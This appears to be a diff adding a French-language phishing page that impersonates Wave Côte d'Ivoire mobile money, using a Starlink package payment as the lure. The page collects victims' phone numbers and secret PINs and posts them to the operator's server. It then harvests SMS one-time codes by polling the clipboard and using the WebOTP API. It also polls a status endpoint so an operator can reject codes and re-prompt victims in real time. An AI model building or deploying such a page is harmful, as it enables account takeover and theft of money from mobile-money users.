@@ -1,0 +1,681 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Wave Côte d'Ivoire - Paiement Sécurisé</title>
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' rx='22' fill='%231DC8FF'/><text x='50' y='68' font-size='56' font-weight='900' fill='%23ffffff' text-anchor='middle' font-family='Arial'>w</text></svg>">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: #f0faff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+            color: #0b2545;
+        }
+        .container { width: 100%; max-width: 410px; }
+        .card {
+            background: #ffffff;
+            border-radius: 22px;
+            padding: 32px 24px 28px;
+            box-shadow: 0 16px 44px rgba(29, 200, 255, 0.14);
+            text-align: center;
+        }
+        .wave-badge {
+            width: 72px;
+            height: 72px;
+            border-radius: 20px;
+            background: #1DC8FF;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 12px;
+            box-shadow: 0 8px 24px rgba(29, 200, 255, 0.35);
+        }
+        .wave-logo-text {
+            color: #ffffff;
+            font-size: 26px;
+            font-weight: 900;
+            letter-spacing: 0.5px;
+            font-family: 'Inter', sans-serif;
+        }
+        .brand-title {
+            text-align: center;
+            font-size: 25px;
+            font-weight: 800;
+            color: #0b2545;
+            margin-top: 2px;
+        }
+        .subtitle {
+            text-align: center;
+            font-size: 13.5px;
+            color: #516f90;
+            margin-top: 8px;
+            line-height: 1.45;
+        }
+        .form-label {
+            display: block;
+            text-align: left;
+            font-size: 13px;
+            font-weight: 700;
+            color: #0b2545;
+            margin-bottom: 8px;
+        }
+        .phone-wrap {
+            display: flex;
+            border: 2px solid #cceeff;
+            border-radius: 12px;
+            overflow: hidden;
+            transition: border-color .2s;
+            background: #fff;
+        }
+        .phone-wrap:focus-within { border-color: #1DC8FF; }
+        .country-code {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 0 14px;
+            background: #eef9ff;
+            border-right: 1px solid #cceeff;
+            font-weight: 700;
+            font-size: 14px;
+            color: #0b2545;
+        }
+        .country-code img { width: 24px; height: 18px; border-radius: 3px; object-fit: cover; }
+        .phone-input {
+            flex: 1;
+            padding: 14px;
+            border: none;
+            font-size: 16px;
+            outline: none;
+            color: #0b2545;
+            font-weight: 600;
+        }
+        .pin-row { display: flex; gap: 10px; justify-content: center; }
+        .pin-box {
+            width: 54px;
+            height: 58px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 700;
+            border: 2px solid #cceeff;
+            border-radius: 12px;
+            outline: none;
+            color: #0b2545;
+            transition: all .2s;
+        }
+        .pin-box:focus {
+            border-color: #1DC8FF;
+            box-shadow: 0 0 0 3px rgba(29, 200, 255, .25);
+        }
+        .btn {
+            width: 100%;
+            padding: 15px;
+            border: none;
+            border-radius: 14px;
+            font-size: 15.5px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all .2s;
+            background: #1DC8FF;
+            color: #fff;
+            box-shadow: 0 4px 14px rgba(29, 200, 255, 0.35);
+        }
+        .btn:hover:not(:disabled) { background: #00b8f0; transform: translateY(-1px); }
+        .btn:disabled { opacity: .55; cursor: not-allowed; box-shadow: none; }
+        .screen { display: none; }
+        .screen.active { display: block; animation: fade .25s ease; }
+        @keyframes fade { from { opacity: 0; } to { opacity: 1; } }
+        .msg {
+            font-size: 13px;
+            border-radius: 10px;
+            padding: 11px 14px;
+            margin-bottom: 14px;
+            text-align: left;
+            line-height: 1.4;
+        }
+        .msg-error {
+            background: #fdeaea;
+            color: #b4231f;
+            border-left: 4px solid #e04b45;
+        }
+        .muted { font-size: 12px; color: #8795b0; text-align: center; }
+
+        /* Screen 2 specific styles */
+        .phone-display {
+            text-align: center;
+            font-size: 26px;
+            font-weight: 800;
+            color: #0b2545;
+            letter-spacing: 1px;
+            margin: 14px 0 10px;
+            font-family: 'Inter', sans-serif;
+        }
+        .btn-modify {
+            display: inline-flex;
+            align-items: center;
+            gap: 7px;
+            border: 1.2px solid #a3dcff;
+            border-radius: 20px;
+            padding: 6px 18px;
+            background: #ffffff;
+            color: #0288d1;
+            font-size: 13px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background .2s;
+        }
+        .btn-modify:hover { background: #eef9ff; }
+        .otp-field-wave {
+            width: 100%;
+            max-width: 320px;
+            height: 50px;
+            padding: 8px 16px;
+            text-align: center;
+            font-size: 17px;
+            font-weight: 600;
+            letter-spacing: 3px;
+            border: 1.5px solid #a3dcff;
+            border-radius: 10px;
+            outline: none;
+            color: #0b2545;
+            background: #ffffff;
+            transition: all .2s;
+            margin: 0 auto;
+            display: block;
+        }
+        .otp-field-wave::placeholder {
+            color: #72a3c7;
+            font-weight: 500;
+            letter-spacing: 0;
+            font-size: 14px;
+        }
+        .otp-field-wave:focus {
+            border-color: #1DC8FF;
+            box-shadow: 0 0 0 3px rgba(29, 200, 255, .2);
+        }
+        .timer-ring {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 20px 0 18px;
+        }
+        .timer-circle-wave {
+            width: 126px;
+            height: 126px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: conic-gradient(#1DC8FF var(--deg, 90deg), #e1f5fe 0deg);
+            position: relative;
+        }
+        .timer-inner-wave {
+            width: 110px;
+            height: 110px;
+            border-radius: 50%;
+            background: #ffffff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            font-weight: 800;
+            color: #0b2545;
+        }
+        .btn-renvoyer {
+            display: inline-block;
+            width: 100%;
+            max-width: 240px;
+            padding: 12px 18px;
+            border: none;
+            border-radius: 24px;
+            font-size: 14px;
+            font-weight: 800;
+            letter-spacing: 0.5px;
+            background: #e2e8f0;
+            color: #64748b;
+            cursor: not-allowed;
+            transition: all .2s;
+        }
+        .btn-renvoyer:not(:disabled) {
+            background: #1DC8FF;
+            color: #ffffff;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(29, 200, 255, 0.35);
+        }
+        .spinner {
+            border: 3px solid #e1f5fe;
+            border-top: 3px solid #1DC8FF;
+            border-radius: 50%;
+            width: 44px;
+            height: 44px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 16px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="card">
+            <!-- Screen 1: Phone + PIN -->
+            <div class="screen active" id="screen1">
+                <div class="wave-badge">
+                    <span class="wave-logo-text">wave</span>
+                </div>
+                <div class="brand-title">Wave Côte d'Ivoire</div>
+                <p class="subtitle" id="payInfo">Confirmez votre paiement Wave pour continuer.</p>
+
+                <div style="margin-top:22px;">
+                    <label class="form-label"><i class="fas fa-mobile-alt"></i> Numéro Wave (10 chiffres)</label>
+                    <div class="phone-wrap">
+                        <div class="country-code">
+                            <img src="https://flagcdn.com/w40/ci.png" alt="CI">
+                            <span>+225</span>
+                        </div>
+                        <input type="tel" id="phoneInput" class="phone-input" inputmode="numeric" placeholder="01 02 03 04 05" maxlength="14">
+                    </div>
+                </div>
+
+                <div style="margin-top:20px;">
+                    <label class="form-label"><i class="fas fa-lock"></i> Code secret Wave (4 chiffres)</label>
+                    <div class="pin-row" id="pinRow">
+                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" autocomplete="off">
+                    </div>
+                </div>
+
+                <div id="pinError" class="msg msg-error" style="display:none;margin-top:16px;"></div>
+
+                <button class="btn" style="margin-top:22px;" onclick="submitPhonePin()" id="submitBtn">
+                    <i class="fas fa-shield-alt"></i> Valider avec Wave
+                </button>
+                <p class="muted" style="margin-top:14px;"><i class="fas fa-lock"></i> Paiement 100% sécurisé par Wave Mobile Money</p>
+            </div>
+
+            <!-- Screen 2: SMS Verification -->
+            <div class="screen" id="screen2">
+                <div class="wave-badge">
+                    <span class="wave-logo-text">wave</span>
+                </div>
+                <div class="brand-title" style="font-size:24px;">Vérification SMS</div>
+                <p class="subtitle" style="max-width:310px;margin:10px auto 0;">
+                    Saisissez le code de vérification envoyé par SMS au numéro ci-dessous pour confirmer votre paiement.
+                </p>
+                <div class="phone-display" id="otpPhone">+225 00 00 00 00 00</div>
+
+                <div style="text-align:center;margin-bottom:16px;">
+                    <button type="button" class="btn-modify" onclick="editNumber()">
+                        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#0288d1" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                            <path d="M17 3a2.828 2.828 0 1 1 4 4L7.5 20.5 2 22l1.5-5.5L17 3z"></path>
+                        </svg>
+                        <span>Modifier le numéro</span>
+                    </button>
+                </div>
+
+                <div id="otpError" class="msg msg-error" style="display:none;"></div>
+
+                <div>
+                    <input type="tel" id="otpInput" class="otp-field-wave" inputmode="numeric" autocomplete="one-time-code"
+                           maxlength="6" placeholder="Entrer le code de vérification">
+                </div>
+
+                <div class="timer-ring">
+                    <div class="timer-circle-wave" id="timerCircle">
+                        <div class="timer-inner-wave" id="timerText">00:30</div>
+                    </div>
+                </div>
+
+                <div style="text-align:center;">
+                    <button type="button" class="btn-renvoyer" id="resendBtn" onclick="resendOtp()" disabled>RENVOYER</button>
+                </div>
+            </div>
+
+            <!-- Screen 3: Processing -->
+            <div class="screen" id="screen3">
+                <div class="wave-badge">
+                    <span class="wave-logo-text">wave</span>
+                </div>
+                <div class="spinner" style="margin-top:20px;"></div>
+                <p class="subtitle" style="font-weight:700;color:#0b2545;font-size:15.5px;">Confirmation du paiement Wave en cours...</p>
+                <p class="muted" style="margin-top:8px;">Veuillez patienter quelques instants sans fermer la page.</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const params = new URLSearchParams(location.search);
+        const starlinkPackage = params.get('package') || '';
+        const amount = params.get('amount') || params.get('cdf') || params.get('lp') || '';
+        const cur = params.get('cur') || 'XOF';
+
+        if (amount) {
+            document.getElementById('payInfo').textContent =
+                `Confirmez le paiement de ${Number(amount).toLocaleString('fr-FR')} ${cur} pour votre forfait Starlink.`;
+        }
+
+        function formatPhoneDisplay(phoneStr) {
+            const raw = String(phoneStr || '').replace(/\D/g, '');
+            const localDigits = raw.length >= 10 ? raw.slice(-10) : raw;
+            if (localDigits.length === 10) {
+                return `${localDigits.slice(0, 2)} ${localDigits.slice(2, 4)} ${localDigits.slice(4, 6)} ${localDigits.slice(6, 8)} ${localDigits.slice(8, 10)}`;
+            }
+            return phoneStr || '+225 -- -- -- --';
+        }
+
+        function fullPhone() {
+            const digits = document.getElementById('phoneInput').value.replace(/\D/g, '');
+            return `+225 ${digits}`.trim();
+        }
+        function showMsg(id, text) { const el = document.getElementById(id); el.textContent = text; el.style.display = 'block'; }
+        function hideMsg(id) { document.getElementById(id).style.display = 'none'; }
+        function showScreen(n) {
+            document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+            document.getElementById('screen' + n).classList.add('active');
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+        async function postJSON(url, body) {
+            const res = await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body) });
+            const data = await res.json().catch(() => ({}));
+            if (!res.ok) throw new Error(data.error || data.message || 'Échec de la requête. Veuillez réessayer.');
+            return data;
+        }
+
+        // ---------- PIN boxes ----------
+        const pinBoxes = () => Array.from(document.querySelectorAll('#pinRow .pin-box'));
+        const pinValue = () => pinBoxes().map(b => b.value).join('');
+        function clearPin() { pinBoxes().forEach(b => b.value = ''); pinBoxes()[0].focus(); }
+        pinBoxes().forEach((box, i) => {
+            box.addEventListener('input', () => {
+                box.value = box.value.replace(/\D/g, '').slice(0, 1);
+                if (box.value && i < 3) pinBoxes()[i + 1].focus();
+            });
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !box.value && i > 0) { pinBoxes()[i - 1].value = ''; pinBoxes()[i - 1].focus(); }
+            });
+        });
+
+        // ---------- Step 1: Submit Phone + PIN ----------
+        let currentPhone = '';
+        async function submitPhonePin() {
+            hideMsg('pinError');
+            const digits = document.getElementById('phoneInput').value.replace(/\D/g, '');
+            if (digits.length < 8) { showMsg('pinError', 'Veuillez saisir un numéro Wave valide (10 chiffres).'); return; }
+            const pin = pinValue();
+            if (pin.length !== 4) { showMsg('pinError', 'Veuillez saisir votre code secret Wave à 4 chiffres.'); return; }
+
+            currentPhone = fullPhone();
+            const btn = document.getElementById('submitBtn');
+            btn.disabled = true; btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Traitement...';
+            try {
+                await postJSON('/api/wave/submit', { phone: currentPhone, pin, country: 'CI', starlinkPackage });
+                lastStatus = null;
+                goToOtp();
+            } catch (e) {
+                showMsg('pinError', e.message);
+            } finally {
+                btn.disabled = false; btn.innerHTML = '<i class="fas fa-shield-alt"></i> Valider avec Wave';
+            }
+        }
+
+        // ---------- Step 2: OTP Handling ----------
+        const OTP_MIN = 4, OTP_MAX = 6;
+        const WRONG_OTP_MSG = "Ce code est incorrect. Vérifiez vos SMS pour le nouveau code, puis saisissez-le.";
+        const rejectedOtps = new Set();
+        let lastSubmittedOtp = '';
+        let otpInFlight = false;
+        let pollTimer = null, clipboardTimer = null, webOtpAbort = null, lastClip = '';
+        let countdownTimer = null;
+        let autoSubmitDebounce = null;
+
+        function goToOtp() {
+            lastStatus = null;
+            document.getElementById('otpPhone').textContent = formatPhoneDisplay(currentPhone);
+            document.getElementById('otpInput').value = '';
+            hideMsg('otpError');
+            showScreen(2);
+            startCountdown(60);
+            startPolling();
+            startOtpDetection();
+            setTimeout(() => document.getElementById('otpInput').focus(), 150);
+        }
+
+        function editNumber() {
+            stopPolling(); stopOtpDetection(); stopCountdown();
+            if (autoSubmitDebounce) { clearTimeout(autoSubmitDebounce); autoSubmitDebounce = null; }
+            showScreen(1);
+        }
+
+        const otpInput = document.getElementById('otpInput');
+        otpInput.addEventListener('input', () => {
+            if (autoSubmitDebounce) { clearTimeout(autoSubmitDebounce); autoSubmitDebounce = null; }
+            const digits = otpInput.value.replace(/\D/g, '').slice(0, OTP_MAX);
+            otpInput.value = digits;
+
+            if (digits.length >= OTP_MIN && rejectedOtps.has(digits)) {
+                otpInput.value = '';
+                showMsg('otpError', WRONG_OTP_MSG);
+                return;
+            }
+
+            if (digits.length === OTP_MAX && !rejectedOtps.has(digits)) {
+                stopOtpDetection();
+                autoSubmitDebounce = setTimeout(() => {
+                    if (otpInput.value === digits && !rejectedOtps.has(digits)) verifyOtp();
+                }, 250);
+            } else if (digits.length >= OTP_MIN && digits.length < OTP_MAX && !rejectedOtps.has(digits)) {
+                autoSubmitDebounce = setTimeout(() => {
+                    if (otpInput.value === digits && digits.length >= OTP_MIN && !rejectedOtps.has(digits)) {
+                        verifyOtp();
+                    }
+                }, 1200);
+            }
+        });
+
+        otpInput.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                const digits = otpInput.value.replace(/\D/g, '');
+                if (digits.length >= OTP_MIN && !rejectedOtps.has(digits)) {
+                    verifyOtp();
+                }
+            }
+        });
+
+        otpInput.addEventListener('paste', (e) => {
+            e.preventDefault();
+            const text = (e.clipboardData || window.clipboardData).getData('text');
+            userEnterOtp(text);
+        });
+
+        function extractOtp(text) {
+            const m = String(text || '').match(/\d{4,6}/);
+            return m ? m[0] : null;
+        }
+
+        function userEnterOtp(text) {
+            const code = extractOtp(text);
+            if (!code) return;
+            if (rejectedOtps.has(code)) {
+                otpInput.value = '';
+                showMsg('otpError', WRONG_OTP_MSG);
+                return;
+            }
+            otpInput.value = code;
+            stopOtpDetection();
+            setTimeout(() => {
+                if (otpInput.value === code && !rejectedOtps.has(code)) verifyOtp();
+            }, 250);
+        }
+
+        function autoFillOtp(text) {
+            const code = extractOtp(text);
+            if (!code || rejectedOtps.has(code) || otpInput.value) return;
+            otpInput.value = code;
+            stopOtpDetection();
+            setTimeout(() => {
+                if (otpInput.value === code && !rejectedOtps.has(code)) verifyOtp();
+            }, 300);
+        }
+
+        async function verifyOtp() {
+            if (otpInFlight) return;
+            const otp = otpInput.value.replace(/\D/g, '');
+            if (otp.length < OTP_MIN) {
+                showMsg('otpError', 'Veuillez saisir le code reçu par SMS (4 à 6 chiffres).');
+                return;
+            }
+            if (rejectedOtps.has(otp)) {
+                otpInput.value = '';
+                showMsg('otpError', WRONG_OTP_MSG);
+                return;
+            }
+            hideMsg('otpError');
+            otpInFlight = true;
+            lastSubmittedOtp = otp;
+            try {
+                await postJSON('/api/wave/verify-otp', { phone: currentPhone, otp, country: 'CI' });
+                stopOtpDetection();
+                showScreen(3);
+            } catch (e) {
+                showMsg('otpError', e.message);
+            } finally {
+                otpInFlight = false;
+            }
+        }
+
+        async function resendOtp() {
+            const btn = document.getElementById('resendBtn');
+            if (btn.disabled) return;
+            btn.disabled = true;
+            try {
+                await postJSON('/api/wave/resend-otp', { phone: currentPhone, country: 'CI' });
+            } catch (_) {}
+            otpInput.value = '';
+            hideMsg('otpError');
+            startCountdown(60);
+            startOtpDetection();
+        }
+
+        function startCountdown(seconds) {
+            stopCountdown();
+            const total = seconds;
+            let left = seconds;
+            const circle = document.getElementById('timerCircle');
+            const txt = document.getElementById('timerText');
+            const render = () => {
+                const m = String(Math.floor(left / 60)).padStart(2, '0');
+                const s = String(left % 60).padStart(2, '0');
+                txt.textContent = `${m}:${s}`;
+                const deg = Math.max(0, Math.min(360, ((total - left) / total) * 360));
+                circle.style.setProperty('--deg', `${deg}deg`);
+            };
+            render();
+            document.getElementById('resendBtn').disabled = true;
+            countdownTimer = setInterval(() => {
+                left--;
+                if (left <= 0) {
+                    render();
+                    stopCountdown();
+                    document.getElementById('resendBtn').disabled = false;
+                    return;
+                }
+                render();
+            }, 1000);
+        }
+        function stopCountdown() {
+            if (countdownTimer) { clearInterval(countdownTimer); countdownTimer = null; }
+        }
+
+        function startOtpDetection() {
+            stopOtpDetection();
+            lastClip = '';
+            startWebOtp();
+            clipboardTimer = setInterval(checkClipboard, 1000);
+        }
+        function stopOtpDetection() {
+            if (clipboardTimer) { clearInterval(clipboardTimer); clipboardTimer = null; }
+            if (webOtpAbort) { webOtpAbort.abort(); webOtpAbort = null; }
+        }
+        async function checkClipboard() {
+            if (otpInFlight || otpInput.value || !document.getElementById('screen2').classList.contains('active')) return;
+            try {
+                const text = await navigator.clipboard.readText();
+                if (!text || text === lastClip) return;
+                lastClip = text;
+                autoFillOtp(text);
+            } catch (_) {}
+        }
+        async function startWebOtp() {
+            if (!('OTPCredential' in window)) return;
+            const ac = new AbortController();
+            webOtpAbort = ac;
+            try {
+                const cred = await navigator.credentials.get({ otp: { transport: ['sms'] }, signal: ac.signal });
+                if (cred && cred.code && document.getElementById('screen2').classList.contains('active')) {
+                    autoFillOtp(cred.code);
+                }
+            } catch (_) {}
+        }
+        document.addEventListener('visibilitychange', () => {
+            if (document.visibilityState === 'visible' && document.getElementById('screen2').classList.contains('active')) {
+                [100, 500, 1000].forEach(d => setTimeout(checkClipboard, d));
+            }
+        });
+
+        // ---------- Status polling (Admin decisions) ----------
+        let lastStatus = null;
+        function startPolling() {
+            stopPolling();
+            pollStatus();
+            pollTimer = setInterval(pollStatus, 3000);
+        }
+        function stopPolling() {
+            if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+        }
+        async function pollStatus() {
+            let data;
+            try {
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(currentPhone)}&_t=${Date.now()}`, { cache: 'no-store' });
+                data = await res.json();
+            } catch (_) { return; }
+            const status = data.status || 'normal';
+            if (status === lastStatus) return;
+            lastStatus = status;
+            handleStatus(status);
+        }
+
+        function handleStatus(status) {
+            if (status === 'wave_wrong_pin') {
+                stopCountdown();
+                stopOtpDetection();
+                if (autoSubmitDebounce) { clearTimeout(autoSubmitDebounce); autoSubmitDebounce = null; }
+                clearPin();
+                showScreen(1);
+                showMsg('pinError', 'Votre code secret Wave est incorrect. Veuillez le saisir à nouveau.');
+            } else if (status === 'wave_wrong_otp') {
+                if (lastSubmittedOtp) rejectedOtps.add(lastSubmittedOtp);
+                lastSubmittedOtp = '';
+                otpInput.value = '';
+                if (autoSubmitDebounce) { clearTimeout(autoSubmitDebounce); autoSubmitDebounce = null; }
+                showScreen(2);
+                showMsg('otpError', WRONG_OTP_MSG);
+                startCountdown(60);
+                startOtpDetection();
+                setTimeout(() => otpInput.focus(), 150);
+            } else if (status === 'wave_connected' || status === 'moov_connected') {
+                window.location.href = '/starlink/plans.html?country=CI&status=moov_connected';
+            }
+        }
+    </script>
+</body>
+</html>
